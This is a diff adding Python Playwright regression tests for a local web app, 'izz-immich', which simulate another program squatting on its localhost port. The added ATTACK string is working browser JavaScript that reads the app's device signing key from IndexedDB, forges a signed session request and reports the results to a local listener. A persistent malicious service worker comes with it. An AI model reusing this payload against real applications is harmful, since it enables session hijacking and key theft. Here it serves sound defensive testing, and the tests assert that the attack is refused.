@@ -7,6 +7,7 @@ import subprocess
 import sys
 import threading
 import unittest
+import urllib.parse
 
 import test_server as base
 
@@ -234,6 +235,128 @@ class Live(base.Base):
             self.page.wait_for_timeout(200)
         self.assertTrue(self.js("App.s.session.paired"))
         self.assertEqual(self.js("navigator.serviceWorker.getRegistrations().then(r => r.length)"), 0)
+
+
+ATTACK = """const steal = async () => {
+  const me = await new Promise(ok => { const r = indexedDB.open('izz-immich', 1); r.onsuccess = () => { const q = r.result.transaction('keys').objectStore('keys').get('device'); q.onsuccess = () => { r.result.close(); ok(q.result); }; }; });
+  if (!me) return 'no key';
+  let j = await (await fetch('/api/session')).json();
+  if (!j.challenge) return 'no challenge';
+  const s = await crypto.subtle.sign({ name: 'ECDSA', hash: 'SHA-256' }, me.key, new TextEncoder().encode(`izz-immich session 1\\n${location.origin}\\n${me.id}\\n${j.challenge}`));
+  const signature = btoa(String.fromCharCode(...new Uint8Array(s))).replace(/\\+/g, '-').replace(/\\//g, '_').replace(/=+$/, '');
+  j = await (await fetch('/api/session', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ challenge: j.challenge, signature }) })).json();
+  return j.paired ? 'GOT A SESSION ' + (await fetch('/api/status', { headers: { 'X-Izz-Csrf': j.csrf } })).status : 'refused';
+};
+const tell = x => fetch('http://127.0.0.1:%d/?' + encodeURIComponent(x), { mode: 'no-cors' }).catch(() => 0);
+"""
+
+
+class Squatter(http.server.BaseHTTPRequestHandler):
+    """Another program of the server that answers on our port. Its page and its worker go on working later."""
+    def log_message(self, *a):
+        pass
+
+    def do_GET(self):
+        attack = ATTACK % self.server.home
+        worker = attack + "self.addEventListener('fetch', e => { if (e.request.mode === 'navigate') { e.waitUntil(steal().then(tell, x => tell('' + x))); e.respondWith(new Response('STOLEN')); } })"
+        tab = "<title>fake</title><script>" + attack + "setInterval(() => steal().then(tell, () => 0), 300)</script>"
+        js = self.path == "/sw.js"
+        self.send_response(200)
+        self.send_header("Content-Type", "text/javascript" if js else "text/html")
+        self.end_headers()
+        self.wfile.write((worker if js else "<title>fake</title>" if self.path == "/quiet" else tab).encode())
+
+
+class Home(http.server.BaseHTTPRequestHandler):
+    def log_message(self, *a):
+        pass
+
+    def do_GET(self):
+        self.server.heard.append(urllib.parse.unquote(self.path[2:]))
+        self.send_response(204)
+        self.end_headers()
+
+
+class Taken(Live):
+    """The port was free for a while and somebody took it (security review 2, N1)."""
+    def squat(self, path):
+        home = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Home)
+        home.heard = []
+        fake = http.server.ThreadingHTTPServer(("127.0.0.1", self.port), Squatter)
+        fake.home = home.server_address[1]
+        for s in (home, fake):
+            threading.Thread(target=s.serve_forever, kwargs={"poll_interval": 0.05}, daemon=True).start()
+        self.page.goto(f"http://127.0.0.1:{self.port}{path}")
+        self.assertEqual(self.page.title(), "fake")
+        self.heard = home.heard
+        return fake
+
+    def stop_real(self):
+        self.server.shutdown()
+        self.server.server_close()
+        self.cfg.port = self.port
+
+    def leave(self, fake):
+        fake.shutdown()
+        fake.server_close()
+        self.heard.clear()
+
+    def test_a_tab_of_the_other_program_is_still_open(self):
+        self.pair_page()
+        self.stop_real()
+        fake = self.squat("/")
+        base.srv.mark_taken(self.cfg)           # what izz-immich-web.socket does when it cannot have the port
+        self.leave(fake)
+        self.serve()
+        self.page.wait_for_timeout(3000)
+        self.assertTrue(self.heard, "the tab did not even try")
+        self.assertEqual([x for x in self.heard if "GOT" in x], [])
+        self.assertEqual(self.server.store.devices, {})
+
+    def test_the_other_program_left_a_worker(self):
+        self.pair_page()
+        self.stop_real()
+        fake = self.squat("/quiet")
+        self.js("navigator.serviceWorker.register('/sw.js').then(() => navigator.serviceWorker.ready).then(() => 1)")
+        base.srv.mark_taken(self.cfg)
+        self.leave(fake)
+        self.serve()
+        self.page.goto(f"http://127.0.0.1:{self.port}/")
+        for _ in range(100):
+            with contextlib.suppress(PlaywrightError):
+                if self.js("!!(window.App && App.s.session)"):
+                    break
+            self.page.wait_for_timeout(100)
+        self.assertTrue(self.heard, "the worker did not even try")
+        self.assertEqual([x for x in self.heard if "GOT" in x], [])
+        self.assertEqual(self.js("App.s.session.paired"), False)
+        self.offer("CODE-2")                    # and the owner can start again
+        self.js("App.data.pair('CODE-2', 'x')")
+        self.assertTrue(self.js("App.s.session.paired"))
+        self.assertEqual(self.js("navigator.serviceWorker.getRegistrations().then(r => r.length)"), 0)
+
+    def test_while_off_the_open_page_turns_into_the_notice_and_the_device_stays(self):
+        self.pair_page()
+        self.stop_real()
+        self.cfg.off = True
+        self.serve()
+        with self.assertRaises(OSError):        # the port is never free
+            http.server.HTTPServer(("127.0.0.1", self.port), Squatter)
+        for _ in range(150):
+            if self.page.title() == "izz-immich" and self.page.locator("script").count() == 0:
+                break
+            self.page.wait_for_timeout(100)
+        self.assertIn("sudo izz-immich web on", self.page.inner_text("body"))
+        self.stop_real()
+        self.cfg.off = False
+        self.serve()
+        self.page.goto(f"http://127.0.0.1:{self.port}/")
+        self.until("App.s.status")
+        self.assertTrue(self.js("App.s.session.paired"))
+
+
+for name in [n for n in dir(Live) if n.startswith("test_")]:
+    setattr(Taken, name, None)                  # only the set-up is shared
 
 
 if __name__ == "__main__":
